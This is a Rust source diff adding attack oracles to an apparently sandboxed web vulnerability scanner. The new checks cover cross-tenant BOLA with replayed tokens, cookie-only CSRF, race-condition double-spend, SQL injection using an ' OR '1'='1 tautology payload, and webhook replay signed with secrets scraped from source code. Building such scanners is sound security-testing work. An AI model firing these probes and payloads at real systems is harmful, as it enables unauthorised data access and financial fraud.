@@ -1,5 +1,5 @@
 use std::{
-    collections::{BTreeMap, BTreeSet, HashMap},
+    collections::{BTreeSet, HashMap},
     fs,
     net::SocketAddr,
     path::{Path, PathBuf},
@@ -16,7 +16,7 @@ use crate::{
     finding::{
         Finding, RetestResult, RetestTarget, RetestVerdict, append_trajectory,
         ensure_safe_august_dir, http_status, load_finding, replay_finding, replay_request,
-        save_finding, save_findings_list, validate_source,
+        save_finding, save_findings_list, validate_source, write_regression_script,
     },
     sandbox::{create_sandbox, probe_https_via_sandbox, stop_sandbox},
 };
@@ -45,6 +45,8 @@ pub struct AttackOutcome {
     pub probes: Vec<RouteProbeSummary>,
     pub findings: Vec<Finding>,
     pub summary: String,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub regression_scripts: Vec<PathBuf>,
 }
 
 #[derive(Clone, Debug, Serialize)]
@@ -348,16 +350,94 @@ fn extract_uuids_from_str(text: &str) -> Vec<String> {
     found
 }
 
+fn hmac_sha256_hex(key: &[u8], message: &[u8]) -> String {
+    let mut k_block = [0u8; 64];
+    if key.len() > 64 {
+        let mut h = Sha256::new();
+        h.update(key);
+        let digest = h.finalize();
+        k_block[..32].copy_from_slice(&digest);
+    } else {
+        k_block[..key.len()].copy_from_slice(key);
+    }
+    let mut ipad = [0x36u8; 64];
+    let mut opad = [0x5cu8; 64];
+    for i in 0..64 {
+        ipad[i] ^= k_block[i];
+        opad[i] ^= k_block[i];
+    }
+    let mut inner = Sha256::new();
+    inner.update(ipad);
+    inner.update(message);
+    let inner_digest = inner.finalize();
+
+    let mut outer = Sha256::new();
+    outer.update(opad);
+    outer.update(inner_digest);
+    hex::encode(outer.finalize())
+}
+
+fn build_wire_request_with_headers(
+    method: &str,
+    address: SocketAddr,
+    route_path: &str,
+    extra_headers: &[(&str, &str)],
+    json_body: Option<&str>,
+) -> Result<String> {
+    ensure!(
+        route_path.starts_with('/')
+            && !route_path.starts_with("//")
+            && !route_path.chars().any(char::is_control),
+        "Route path must start with a single '/' and contain no control characters"
+    );
+    let clean_method = match method.to_ascii_uppercase().as_str() {
+        "GET" | "POST" | "PUT" | "PATCH" | "DELETE" | "HEAD" => method.to_ascii_uppercase(),
+        _ => "GET".to_string(),
+    };
+    let mut header_block = format!("{clean_method} {route_path} HTTP/1.1\r\nHost: {address}\r\n");
+    for &(name, val) in extra_headers {
+        let clean_name = name.trim();
+        let clean_value = val.trim();
+        ensure!(
+            !clean_name.is_empty()
+                && clean_name
+                    .bytes()
+                    .all(|byte| byte.is_ascii_alphanumeric() || byte == b'-')
+                && !clean_value.chars().any(char::is_control),
+            "Invalid custom HTTP header"
+        );
+        header_block.push_str(&format!("{clean_name}: {clean_value}\r\n"));
+    }
+    if let Some(body) = json_body {
+        header_block.push_str("Content-Type: application/json\r\n");
+        header_block.push_str(&format!("Content-Length: {}\r\n", body.len()));
+        header_block.push_str("Connection: close\r\n\r\n");
+        header_block.push_str(body);
+    } else {
+        header_block.push_str("Connection: close\r\n\r\n");
+    }
+    Ok(header_block)
+}
+
 #[derive(Clone, Debug, Default)]
 struct HarvestedContext {
     uuids: Vec<String>,
     actor_uuids: HashMap<String, String>,
     owner_resource_uuids: HashMap<String, Vec<String>>,
+    actor_tenants: HashMap<String, String>,
+    tenant_records: HashMap<String, Vec<String>>,
     slugs: Vec<String>,
     small_ints: Vec<String>,
     resource_ints: Vec<String>,
     graphql_ops: Vec<(String, bool)>,
     privileged_subs: Vec<String>,
+    webhook_secrets: Vec<String>,
+    redirect_paths: Vec<String>,
+    minted_tokens: Vec<String>,
+    session_cookies: Vec<(String, String)>,
+    query_params: Vec<String>,
+    mint_requests: Vec<String>,
+    login_requests: Vec<String>,
 }
 
 fn harvest_context_from_sources(
@@ -370,6 +450,10 @@ fn harvest_context_from_sources(
     let mut visited_files = BTreeSet::new();
     for route in candidates {
         visited_files.insert(route.source.clone());
+        let lp = route.pattern.to_ascii_lowercase();
+        if lp.contains("redirect") && !route.has_param && !ctx.redirect_paths.contains(&route.probe_path) {
+            ctx.redirect_paths.push(route.probe_path.clone());
+        }
     }
     for fallback in ["app.py", "server.py", "main.py", "src/index.ts", "src/server.ts", "src/main.rs"] {
         visited_files.insert(fallback.to_string());
@@ -436,7 +520,74 @@ fn harvest_context_from_sources(
                 }
             }
 
-            // Harvest nested map keys such as `"alpha": {1: {101: ...}}`
+            // Harvest actor -> tenant bindings (`"alice": {"id": "alice", "tenant": "alpha", ...}`)
+            for actor_opt in [actor_a_id, owner_b_id].into_iter().flatten() {
+                if (line.contains(&format!("\"{actor_opt}\"")) || line.contains(&format!("'{actor_opt}'")))
+                    && let Some(tpos) = line.find("\"tenant\"").or_else(|| line.find("'tenant'"))
+                {
+                    let after_t = &line[tpos + 8..];
+                    if let Some(colon) = after_t.find(':') {
+                        let val_slice = after_t[colon + 1..].trim_start();
+                        if let Some(qch) = val_slice.chars().next().filter(|&c| c == '"' || c == '\'')
+                            && let Some(endq) = val_slice[1..].find(qch)
+                        {
+                            let ten = &val_slice[1..1 + endq];
+                            if !ten.is_empty() {
+                                ctx.actor_tenants.insert(actor_opt.to_string(), ten.to_string());
+                            }
+                        }
+                    }
+                }
+            }
+
+            // Harvest local fixture webhook HMAC secret (`WEBHOOK_SECRET = b"..."` or `"..."`)
+            if line.to_ascii_uppercase().contains("WEBHOOK_SECRET")
+                && let Some((_, rhs)) = line.split_once('=')
+            {
+                let trimmed_rhs = rhs.trim().trim_start_matches('b');
+                if let Some(qch) = trimmed_rhs.chars().next().filter(|&c| c == '"' || c == '\'')
+                    && let Some(endq) = trimmed_rhs[1..].find(qch)
+                {
+                    let sec = &trimmed_rhs[1..1 + endq];
+                    if !sec.is_empty() && sec.len() <= 128 && !ctx.webhook_secrets.contains(&sec.to_string()) {
+                        ctx.webhook_secrets.push(sec.to_string());
+                    }
+                }
+            }
+
+            // Harvest query parameter names (`request.args.get("tenant"`, `request.GET.get("x"`, `c.query("x"`, `req.query.x`)
+            for pat in ["request.args.get(", "request.GET.get(", "c.query(", "c.Query(", "c.queryParam("] {
+                let mut scan = line;
+                while let Some(pos) = scan.find(pat) {
+                    let after = &scan[pos + pat.len()..];
+                    let after_trim = after.trim_start();
+                    if let Some(qc) = after_trim.chars().next().filter(|&c| c == '"' || c == '\'')
+                        && let Some(endq) = after_trim[1..].find(qc)
+                    {
+                        let name = &after_trim[1..1 + endq];
+                        if !name.is_empty()
+                            && name.len() <= 32
+                            && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-')
+                            && !ctx.query_params.contains(&name.to_string())
+                        {
+                            ctx.query_params.push(name.to_string());
+                        }
+                    }
+                    scan = &scan[pos + pat.len()..];
+                }
+            }
+            if let Some(pos) = line.find("req.query.") {
+                let after = &line[pos + "req.query.".len()..];
+                let name: String = after
+                    .chars()
+                    .take_while(|c| c.is_ascii_alphanumeric() || *c == '_')
+                    .collect();
+                if !name.is_empty() && name.len() <= 32 && !ctx.query_params.contains(&name) {
+                    ctx.query_params.push(name);
+                }
+            }
+
+            // Harvest nested map keys such as `"alpha": {1: {101: ...}}` or `"beta": {"rec-beta-1": {...}}`
             let trimmed = line.trim();
             if trimmed.contains(": {") {
                 let is_actor_row = !line_uuids.is_empty()
@@ -451,9 +602,29 @@ fn harvest_context_from_sources(
                         && slug.len() <= 24
                         && slug.chars().all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '-')
                         && !matches!(slug, "id" | "role" | "uuid" | "owner" | "body" | "title" | "data" | "error")
-                        && !ctx.slugs.contains(&slug.to_string())
                     {
-                        ctx.slugs.push(slug.to_string());
+                        if !ctx.slugs.contains(&slug.to_string()) {
+                            ctx.slugs.push(slug.to_string());
+                        }
+                        // Also harvest inner string record key (`"beta": {"rec-beta-1": {`)
+                        let after_outer = &rest[end_q + 1..];
+                        if let Some(brace_pos) = after_outer.find('{') {
+                            let inner = after_outer[brace_pos + 1..].trim_start();
+                            if let Some(iq) = inner.chars().next().filter(|&c| c == '"' || c == '\'')
+                                && let Some(iend) = inner[1..].find(iq)
+                            {
+                                let rec_id = &inner[1..1 + iend];
+                                if !rec_id.is_empty()
+                                    && rec_id.len() <= 48
+                                    && !matches!(rec_id, "owner" | "body" | "title" | "id")
+                                {
+                                    let list = ctx.tenant_records.entry(slug.to_string()).or_default();
+                                    if !list.contains(&rec_id.to_string()) {
+                                        list.push(rec_id.to_string());
+                                    }
+                                }
+                            }
+                        }
                     }
                 }
 
@@ -778,6 +949,7 @@ fn try_graphql_bola_oracle(
                         severity: Some("high".to_string()),
                         category: Some("graphql_bola".to_string()),
                         evidence_refs: Vec::new(),
+                        chain_setup: Vec::new(),
                         retest: Some(RetestTarget {
                             address,
                             owner_request: owner_read_req,
@@ -864,6 +1036,7 @@ fn try_oauth_callback_csrf_oracle(
                 severity: Some("high".to_string()),
                 category: Some("oauth_callback_csrf".to_string()),
                 evidence_refs: Vec::new(),
+                chain_setup: Vec::new(),
                 retest: Some(RetestTarget {
                     address,
                     owner_request: control_req,
@@ -953,6 +1126,7 @@ fn try_jwt_alg_none_oracle(
             severity: Some("critical".to_string()),
             category: Some("jwt_alg_none".to_string()),
             evidence_refs: Vec::new(),
+            chain_setup: Vec::new(),
             retest: Some(RetestTarget {
                 address,
                 owner_request: bad_req,
@@ -1052,6 +1226,7 @@ fn try_path_traversal_oracle(
                 severity: Some("high".to_string()),
                 category: Some("path_traversal".to_string()),
                 evidence_refs: Vec::new(),
+                chain_setup: Vec::new(),
                 retest: Some(RetestTarget {
                     address,
                     owner_request: control_req,
@@ -1169,6 +1344,7 @@ fn try_mass_assignment_oracle(
             severity: Some("high".to_string()),
             category: Some("mass_assignment".to_string()),
             evidence_refs: Vec::new(),
+            chain_setup: Vec::new(),
             retest: Some(RetestTarget {
                 address,
                 owner_request: baseline_req,
@@ -1309,6 +1485,7 @@ fn try_nested_invariant_drift_oracle(
             severity: Some("high".to_string()),
             category: Some("nested_scope_bypass".to_string()),
             evidence_refs: Vec::new(),
+            chain_setup: Vec::new(),
             retest: Some(RetestTarget {
                 address,
                 owner_request: req_a,
@@ -1327,6 +1504,605 @@ fn try_nested_invariant_drift_oracle(
             },
             finding,
         )));
+    }
+    Ok(None)
+}
+
+fn extract_json_number_field(body: &str, keys: &[&str]) -> Option<i64> {
+    let parsed: serde_json::Value = serde_json::from_str(body).ok()?;
+    for key in keys {
+        if let Some(n) = parsed.get(key).and_then(serde_json::Value::as_i64) {
+            return Some(n);
+        }
+    }
+    if let Some(obj) = parsed.as_object() {
+        for v in obj.values() {
+            for key in keys {
+                if let Some(n) = v.get(key).and_then(serde_json::Value::as_i64) {
+                    return Some(n);
+                }
+            }
+        }
+    }
+    None
+}
+
+fn percent_encode_query_component(raw: &str) -> String {
+    let mut out = String::with_capacity(raw.len());
+    for ch in raw.chars() {
+        match ch {
+            'A'..='Z' | 'a'..='z' | '0'..='9' | '-' | '_' | '.' | '~' | '\'' => out.push(ch),
+            _ => {
+                let mut buf = [0u8; 4];
+                for b in ch.encode_utf8(&mut buf).as_bytes() {
+                    out.push_str(&format!("%{b:02X}"));
+                }
+            }
+        }
+    }
+    out
+}
+
+fn substitute_tenant_leaf_path(pattern: &str, tenant_val: &str, leaf_val: &str) -> String {
+    let mut segs = Vec::new();
+    for seg in pattern.split('/') {
+        if seg.is_empty() {
+            continue;
+        }
+        if is_param_segment(seg) {
+            let lower = seg.to_ascii_lowercase();
+            if lower.contains("tenant")
+                || lower.contains("org")
+                || lower.contains("workspace")
+                || lower.contains("slug")
+            {
+                segs.push(tenant_val.to_string());
+            } else {
+                segs.push(leaf_val.to_string());
+            }
+        } else {
+            segs.push(seg.to_string());
+        }
+    }
+    format!("/{}", segs.join("/"))
+}
+
+// Chained oracle: minted opaque cursor/token harvested at runtime is replayed to reach a victim
+// tenant's nested object. Proof requires (1) baseline denial without the cursor, (2) cross-tenant
+// 200 with the cursor, and (3) victim-tenant markers present in the leaked body.
+fn try_chained_cursor_bola_oracle(
+    address: SocketAddr,
+    candidate: &DiscoveredRoute,
+    actor_a_header: &str,
+    harvested: &HarvestedContext,
+    title_override: Option<&str>,
+) -> Result<Option<(RouteProbeSummary, Finding)>> {
+    if candidate.method != "GET"
+        || count_route_params(&candidate.pattern) < 2
+        || harvested.minted_tokens.is_empty()
+    {
+        return Ok(None);
+    }
+    let lower_pat = candidate.pattern.to_ascii_lowercase();
+    if !(lower_pat.contains("tenant") || lower_pat.contains("org") || lower_pat.contains("workspace")) {
+        return Ok(None);
+    }
+
+    let actor_a_id = extract_actor_identifier(actor_a_header);
+    let own_tenant = actor_a_id
+        .as_deref()
+        .and_then(|id| harvested.actor_tenants.get(id))
+        .cloned();
+    let victim_tenant = harvested
+        .slugs
+        .iter()
+        .find(|s| own_tenant.as_deref() != Some(s.as_str()))
+        .cloned()
+        .unwrap_or_else(|| "beta".to_string());
+    let victim_record = harvested
+        .tenant_records
+        .get(&victim_tenant)
+        .and_then(|v| v.first())
+        .cloned()
+        .or_else(|| harvested.resource_ints.first().cloned())
+        .unwrap_or_else(|| "1".to_string());
+    let victim_path = substitute_tenant_leaf_path(&candidate.pattern, &victim_tenant, &victim_record);
+
+    let baseline_req = build_wire_request("GET", address, &victim_path, Some(actor_a_header), None)?;
+    let baseline_resp = replay_request(address, &baseline_req)?;
+    if !matches!(http_status(&baseline_resp), Some(401 | 403)) {
+        return Ok(None);
+    }
+
+    let mut param_names: Vec<String> = vec!["cursor".to_string(), "token".to_string()];
+    for qp in &harvested.query_params {
+        if !param_names.contains(qp) {
+            param_names.push(qp.clone());
+        }
+    }
+
+    for token in harvested.minted_tokens.iter().take(3) {
+        for pname in param_names.iter().take(5) {
+            let replay_path = format!(
+                "{victim_path}?{}={}",
+                pname,
+                percent_encode_query_component(token)
+            );
+            let cross_req = build_wire_request("GET", address, &replay_path, Some(actor_a_header), None)?;
+            let cross_resp = replay_request(address, &cross_req)?;
+            if http_status(&cross_resp) != Some(200) {
+                continue;
+            }
+            let body = http_body(&cross_resp).trim();
+            let victim_leak = body.contains(&victim_tenant) || body.contains(&victim_record);
+            if body.is_empty() || !victim_leak {
+                continue;
+            }
+            let title = title_override.map(ToString::to_string).unwrap_or_else(|| {
+                format!(
+                    "Chained cross-tenant BOLA on GET {victim_path}: minted opaque cursor/token is not bound to its original tenant"
+                )
+            });
+            let chain_setup = harvested
+                .mint_requests
+                .first()
+                .map(|wire| {
+                    vec![crate::finding::ChainSetupStep {
+                        request: wire.clone(),
+                        extract_keys: vec![
+                            "cursor".to_string(),
+                            "token".to_string(),
+                            "api_key".to_string(),
+                            "access_token".to_string(),
+                        ],
+                        replace_token: Some(token.clone()),
+                    }]
+                })
+                .unwrap_or_default();
+            let finding = Finding {
+                title,
+                request: cross_req,
+                response: cross_resp,
+                source: candidate.source.clone(),
+                line: candidate.line,
+                severity: Some("high".to_string()),
+                category: Some("chained_cursor_bola".to_string()),
+                evidence_refs: Vec::new(),
+                chain_setup,
+                retest: Some(RetestTarget {
+                    address,
+                    owner_request: baseline_req,
+                }),
+            };
+            return Ok(Some((
+                RouteProbeSummary {
+                    method: "GET".to_string(),
+                    path: replay_path,
+                    source: candidate.source.clone(),
+                    line: candidate.line,
+                    cross_user_status: Some(200),
+                    owner_status: http_status(&baseline_resp),
+                    verdict: "exposed",
+                    oracle: "chained_cursor_bola",
+                },
+                finding,
+            )));
+        }
+    }
+    Ok(None)
+}
+
+// Cookie CSRF oracle: a state-changing endpoint that accepts cookie-only authentication without
+// any CSRF token is exploitable. Proof requires anonymous denial plus cookie-only success.
+fn try_cookie_csrf_oracle(
+    address: SocketAddr,
+    candidate: &DiscoveredRoute,
+    harvested: &HarvestedContext,
+    title_override: Option<&str>,
+) -> Result<Option<(RouteProbeSummary, Finding)>> {
+    if !matches!(candidate.method.as_str(), "POST" | "PATCH" | "PUT")
+        || harvested.session_cookies.is_empty()
+    {
+        return Ok(None);
+    }
+    let lower_pat = candidate.pattern.to_ascii_lowercase();
+    if !(lower_pat.contains("account")
+        || lower_pat.contains("email")
+        || lower_pat.contains("profile")
+        || lower_pat.contains("settings")
+        || lower_pat.contains("password"))
+    {
+        return Ok(None);
+    }
+
+    let last_seg = candidate.pattern.rsplit('/').next().unwrap_or("").to_ascii_lowercase();
+    let field = if last_seg.contains("email") {
+        "email"
+    } else if last_seg.contains("password") {
+        "password"
+    } else if last_seg.contains("name") {
+        "name"
+    } else {
+        ""
+    };
+    let probe_value = if field == "email" {
+        "august-csrf-probe@example.test"
+    } else {
+        "august-csrf-probe"
+    };
+    let payload = if field.is_empty() {
+        "{}".to_string()
+    } else {
+        format!(r#"{{"{field}":"{probe_value}"}}"#)
+    };
+
+    let unauth_req = build_wire_request(&candidate.method, address, &candidate.probe_path, None, Some(&payload))?;
+    let unauth_status = replay_request(address, &unauth_req)
+        .ok()
+        .and_then(|r| http_status(&r));
+    if !matches!(unauth_status, Some(401 | 403)) {
+        return Ok(None);
+    }
+
+    let cookie_joined = harvested
+        .session_cookies
+        .iter()
+        .map(|(k, v)| format!("{k}={v}"))
+        .collect::<Vec<_>>()
+        .join("; ");
+    let cookie_req = build_wire_request_with_headers(
+        &candidate.method,
+        address,
+        &candidate.probe_path,
+        &[("Cookie", cookie_joined.as_str())],
+        Some(&payload),
+    )?;
+    let cookie_resp = replay_request(address, &cookie_req)?;
+    let cookie_status = http_status(&cookie_resp);
+    if !matches!(cookie_status, Some(200..=299)) {
+        return Ok(None);
+    }
+
+    let title = title_override.map(ToString::to_string).unwrap_or_else(|| {
+        format!(
+            "Cookie-authenticated state change without CSRF token on {} {}",
+            candidate.method, candidate.probe_path
+        )
+    });
+    let chain_setup = harvested
+        .login_requests
+        .first()
+        .map(|wire| {
+            vec![crate::finding::ChainSetupStep {
+                request: wire.clone(),
+                extract_keys: Vec::new(),
+                replace_token: None,
+            }]
+        })
+        .unwrap_or_default();
+    let finding = Finding {
+        title,
+        request: cookie_req,
+        response: cookie_resp,
+        source: candidate.source.clone(),
+        line: candidate.line,
+        severity: Some("high".to_string()),
+        category: Some("cookie_csrf".to_string()),
+        evidence_refs: Vec::new(),
+        chain_setup,
+        retest: Some(RetestTarget {
+            address,
+            owner_request: unauth_req,
+        }),
+    };
+    Ok(Some((
+        RouteProbeSummary {
+            method: candidate.method.clone(),
+            path: candidate.probe_path.clone(),
+            source: candidate.source.clone(),
+            line: candidate.line,
+            cross_user_status: cookie_status,
+            owner_status: unauth_status,
+            verdict: "exposed",
+            oracle: "cookie_csrf",
+        },
+        finding,
+    )))
+}
+
+// Race/double-spend oracle: calibrate the visible balance invariant with a zero-amount control,
+// then fire concurrent full-balance withdrawals. Serially at most one can succeed; two or more
+// concurrent successes prove a check-and-debit race.
+fn try_race_double_spend_oracle(
+    address: SocketAddr,
+    candidate: &DiscoveredRoute,
+    actor_a_header: &str,
+    title_override: Option<&str>,
+) -> Result<Option<(RouteProbeSummary, Finding)>> {
+    if candidate.method != "POST" {
+        return Ok(None);
+    }
+    let control_payload = r#"{"amount":0}"#;
+    let control_req = build_wire_request("POST", address, &candidate.probe_path, Some(actor_a_header), Some(control_payload))?;
+    let control_resp = replay_request(address, &control_req)?;
+    if !matches!(http_status(&control_resp), Some(200..=299)) {
+        return Ok(None);
+    }
+    let control_body = http_body(&control_resp).trim().to_string();
+    let observed_balance = extract_json_number_field(
+        &control_body,
+        &["balance", "credits", "remaining", "quantity", "stock", "inventory"],
+    );
+    let Some(balance) = observed_balance else {
+        return Ok(None);
+    };
+    if balance <= 0 {
+        return Ok(None);
+    }
+
+    let race_payload = format!(r#"{{"amount":{balance}}}"#);
+    let race_req = build_wire_request("POST", address, &candidate.probe_path, Some(actor_a_header), Some(&race_payload))?;
+    let mut handles = Vec::new();
+    for _ in 0..4 {
+        let req_clone = race_req.clone();
+        handles.push(std::thread::spawn(move || {
+            replay_request(address, &req_clone).ok()
+        }));
+    }
+    let mut successes = 0u32;
+    let mut success_bodies = Vec::new();
+    let mut first_response = String::new();
+    for handle in handles {
+        if let Ok(Some(resp)) = handle.join() {
+            if matches!(http_status(&resp), Some(200..=299)) {
+                successes += 1;
+                if first_response.is_empty() {
+                    first_response = resp.clone();
+                }
+                success_bodies.push(http_body(&resp).trim().to_string());
+            }
+        }
+    }
+
+    if successes < 2 {
+        return Ok(None);
+    }
+
+    let title = title_override.map(ToString::to_string).unwrap_or_else(|| {
+        format!(
+            "Race condition / double-spend on POST {}: {successes} concurrent full-balance withdrawals all succeeded",
+            candidate.probe_path
+        )
+    });
+    let finding = Finding {
+        title,
+        request: race_req,
+        response: first_response,
+        source: candidate.source.clone(),
+        line: candidate.line,
+        severity: Some("critical".to_string()),
+        category: Some("race_double_spend".to_string()),
+        evidence_refs: Vec::new(),
+        chain_setup: Vec::new(),
+        retest: Some(RetestTarget {
+            address,
+            owner_request: control_req,
+        }),
+    };
+    Ok(Some((
+        RouteProbeSummary {
+            method: "POST".to_string(),
+            path: candidate.probe_path.clone(),
+            source: candidate.source.clone(),
+            line: candidate.line,
+            cross_user_status: Some(200),
+            owner_status: http_status(&control_resp),
+            verdict: "exposed",
+            oracle: "race_double_spend",
+        },
+        finding,
+    )))
+}
+
+// SQLi error/boolean differential oracle: odd-quote probe must produce a server-side SQL error
+// AND a tautology probe must widen the result set with victim-tenant data. Both halves of the
+// differential are required; a hardened parameterized endpoint fails the first half.
+fn try_sqli_differential_oracle(
+    address: SocketAddr,
+    candidate: &DiscoveredRoute,
+    actor_a_header: &str,
+    harvested: &HarvestedContext,
+    title_override: Option<&str>,
+) -> Result<Option<(RouteProbeSummary, Finding)>> {
+    if candidate.method != "GET" || harvested.query_params.is_empty() {
+        return Ok(None);
+    }
+    let actor_a_id = extract_actor_identifier(actor_a_header);
+    let baseline_val = actor_a_id
+        .as_deref()
+        .and_then(|id| harvested.actor_tenants.get(id))
+        .cloned()
+        .or_else(|| harvested.slugs.first().cloned())
+        .unwrap_or_else(|| "alpha".to_string());
+
+    for pname in harvested.query_params.iter().take(4) {
+        let base_path = format!(
+            "{}?{}={}",
+            candidate.probe_path,
+            pname,
+            percent_encode_query_component(&baseline_val)
+        );
+        let base_req = build_wire_request("GET", address, &base_path, Some(actor_a_header), None)?;
+        let Ok(base_resp) = replay_request(address, &base_req) else {
+            continue;
+        };
+        if http_status(&base_resp) != Some(200) {
+            continue;
+        }
+        let base_body = http_body(&base_resp).trim().to_string();
+
+        let err_path = format!(
+            "{}?{}={}",
+            candidate.probe_path,
+            pname,
+            percent_encode_query_component(&format!("{baseline_val}'"))
+        );
+        let err_req = build_wire_request("GET", address, &err_path, Some(actor_a_header), None)?;
+        let Ok(err_resp) = replay_request(address, &err_req) else {
+            continue;
+        };
+        let err_status = http_status(&err_resp);
+        let err_body = http_body(&err_resp).trim().to_ascii_lowercase();
+        let error_diff = matches!(err_status, Some(500..=599))
+            || err_body.contains("sql syntax")
+            || err_body.contains("sqlstate")
+            || (err_body.contains("sql") && err_body.contains("error"));
+        if !error_diff {
+            continue;
+        }
+
+        let bool_injection = format!("{baseline_val}' OR '1'='1");
+        let bool_path = format!(
+            "{}?{}={}",
+            candidate.probe_path,
+            pname,
+            percent_encode_query_component(&bool_injection)
+        );
+        let bool_req = build_wire_request("GET", address, &bool_path, Some(actor_a_header), None)?;
+        let Ok(bool_resp) = replay_request(address, &bool_req) else {
+            continue;
+        };
+        if http_status(&bool_resp) != Some(200) {
+            continue;
+        }
+        let bool_body = http_body(&bool_resp).trim().to_string();
+        if bool_body == base_body {
+            continue;
+        }
+        let victim_leak = harvested
+            .slugs
+            .iter()
+            .any(|s| s != &baseline_val && bool_body.contains(s.as_str()))
+            || bool_body.to_ascii_lowercase().contains("secret")
+            || bool_body.len() > base_body.len() + (base_body.len() / 3);
+        if !victim_leak {
+            continue;
+        }
+
+        let title = title_override.map(ToString::to_string).unwrap_or_else(|| {
+            format!(
+                "SQL injection error/boolean differential on GET {} (parameter '{pname}')",
+                candidate.probe_path
+            )
+        });
+        let finding = Finding {
+            title,
+            request: bool_req,
+            response: bool_resp,
+            source: candidate.source.clone(),
+            line: candidate.line,
+            severity: Some("critical".to_string()),
+            category: Some("sqli_differential".to_string()),
+            evidence_refs: Vec::new(),
+            chain_setup: Vec::new(),
+            retest: Some(RetestTarget {
+                address,
+                owner_request: base_req,
+            }),
+        };
+        return Ok(Some((
+            RouteProbeSummary {
+                method: "GET".to_string(),
+                path: bool_path,
+                source: candidate.source.clone(),
+                line: candidate.line,
+                cross_user_status: Some(200),
+                owner_status: http_status(&base_resp),
+                verdict: "exposed",
+                oracle: "sqli_differential",
+            },
+            finding,
+        )));
+    }
+    Ok(None)
+}
+
+// Webhook replay oracle: a correctly-signed payload that is accepted twice proves the endpoint
+// has no timestamp/nonce replay protection. Requires the signing secret harvested from source.
+fn try_webhook_replay_oracle(
+    address: SocketAddr,
+    candidate: &DiscoveredRoute,
+    harvested: &HarvestedContext,
+    title_override: Option<&str>,
+) -> Result<Option<(RouteProbeSummary, Finding)>> {
+    if candidate.method != "POST" || harvested.webhook_secrets.is_empty() {
+        return Ok(None);
+    }
+    let uniq = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_secs() % 1_000_000)
+        .unwrap_or(0);
+    let body = format!(r#"{{"payment_id":"augustreplay{uniq}","amount":10,"currency":"usd"}}"#);
+
+    for secret in harvested.webhook_secrets.iter().take(2) {
+        let sig = hmac_sha256_hex(secret.as_bytes(), body.as_bytes());
+        let header_variants: Vec<(&str, String)> = vec![
+            ("X-Signature", sig.clone()),
+            ("X-Hub-Signature-256", format!("sha256={sig}")),
+            ("X-Signature-256", sig.clone()),
+        ];
+        for (hname, hval) in header_variants {
+            let req = build_wire_request_with_headers(
+                "POST",
+                address,
+                &candidate.probe_path,
+                &[(hname, hval.as_str())],
+                Some(&body),
+            )?;
+            let resp_first = replay_request(address, &req)?;
+            if !matches!(http_status(&resp_first), Some(200..=299)) {
+                continue;
+            }
+            let resp_replay = replay_request(address, &req)?;
+            if !matches!(http_status(&resp_replay), Some(200..=299)) {
+                return Ok(None);
+            }
+
+            let title = title_override.map(ToString::to_string).unwrap_or_else(|| {
+                format!(
+                    "Webhook replay on POST {}: identical HMAC-signed payload accepted twice (no timestamp/nonce binding)",
+                    candidate.probe_path
+                )
+            });
+            let finding = Finding {
+                title,
+                request: req,
+                response: resp_replay,
+                source: candidate.source.clone(),
+                line: candidate.line,
+                severity: Some("high".to_string()),
+                category: Some("webhook_replay".to_string()),
+                evidence_refs: Vec::new(),
+                chain_setup: Vec::new(),
+                retest: Some(RetestTarget {
+                    address,
+                    owner_request: build_wire_request("POST", address, &candidate.probe_path, None, None)?,
+                }),
+            };
+            return Ok(Some((
+                RouteProbeSummary {
+                    method: "POST".to_string(),
+                    path: candidate.probe_path.clone(),
+                    source: candidate.source.clone(),
+                    line: candidate.line,
+                    cross_user_status: http_status(&finding.response),
+                    owner_status: Some(200),
+                    verdict: "exposed",
+                    oracle: "webhook_replay",
+                },
+                finding,
+            )));
+        }
     }
     Ok(None)
 }
@@ -1388,6 +2164,40 @@ fn probe_candidate_route(
         }
     }
 
+    // 2.5 Webhook HMAC replay oracle (runs before the SSRF preview block, which also matches `webhook` patterns)
+    if candidate.method == "POST"
+        && (lower_pat.contains("webhook") || lower_pat.contains("/hook") || lower_pat.contains("callback"))
+        && let Some((summary, finding)) =
+            try_webhook_replay_oracle(address, candidate, harvested, title_override)?
+    {
+        return Ok((summary, Some(finding)));
+    }
+
+    // 2.6 Race-condition / double-spend oracle on financial/inventory mutation endpoints
+    if candidate.method == "POST"
+        && (lower_pat.contains("withdraw")
+            || lower_pat.contains("payment")
+            || lower_pat.contains("transfer")
+            || lower_pat.contains("redeem")
+            || lower_pat.contains("checkout")
+            || lower_pat.contains("purchase")
+            || lower_pat.contains("coupon")
+            || lower_pat.contains("spend")
+            || lower_pat.contains("debit"))
+        && let Some((summary, finding)) =
+            try_race_double_spend_oracle(address, candidate, actor_a_header, title_override)?
+    {
+        return Ok((summary, Some(finding)));
+    }
+
+    // 2.7 Cookie-authenticated CSRF oracle on account/profile state-changing endpoints
+    if matches!(candidate.method.as_str(), "POST" | "PATCH" | "PUT")
+        && let Some((summary, finding)) =
+            try_cookie_csrf_oracle(address, candidate, harvested, title_override)?
+    {
+        return Ok((summary, Some(finding)));
+    }
+
     // 3. Path Traversal Oracle on file/path-serving GET routes
     if candidate.method == "GET"
         && candidate.has_param
@@ -1397,6 +2207,21 @@ fn probe_candidate_route(
             || lower_pat.contains("asset"))
         && let Some((summary, finding)) =
             try_path_traversal_oracle(root, address, candidate, actor_a_header, title_override)?
+    {
+        return Ok((summary, Some(finding)));
+    }
+
+    // 3.5 SQLi error/boolean differential oracle on query/filter-like GET endpoints
+    if candidate.method == "GET"
+        && (lower_pat.contains("analytics")
+            || lower_pat.contains("events")
+            || lower_pat.contains("search")
+            || lower_pat.contains("report")
+            || lower_pat.contains("export")
+            || lower_pat.contains("filter")
+            || lower_pat.contains("logs"))
+        && let Some((summary, finding)) =
+            try_sqli_differential_oracle(address, candidate, actor_a_header, harvested, title_override)?
     {
         return Ok((summary, Some(finding)));
     }
@@ -1416,6 +2241,15 @@ fn probe_candidate_route(
             harvested,
             title_override,
         )?
+    {
+        return Ok((summary, Some(finding)));
+    }
+
+    // 4.5 Chained opaque cursor/token cross-tenant BOLA oracle (uses runtime-minted tokens)
+    if candidate.method == "GET"
+        && count_route_params(&candidate.pattern) >= 2
+        && let Some((summary, finding)) =
+            try_chained_cursor_bola_oracle(address, candidate, actor_a_header, harvested, title_override)?
     {
         return Ok((summary, Some(finding)));
     }
@@ -1466,6 +2300,7 @@ fn probe_candidate_route(
                 severity: Some("high".to_string()),
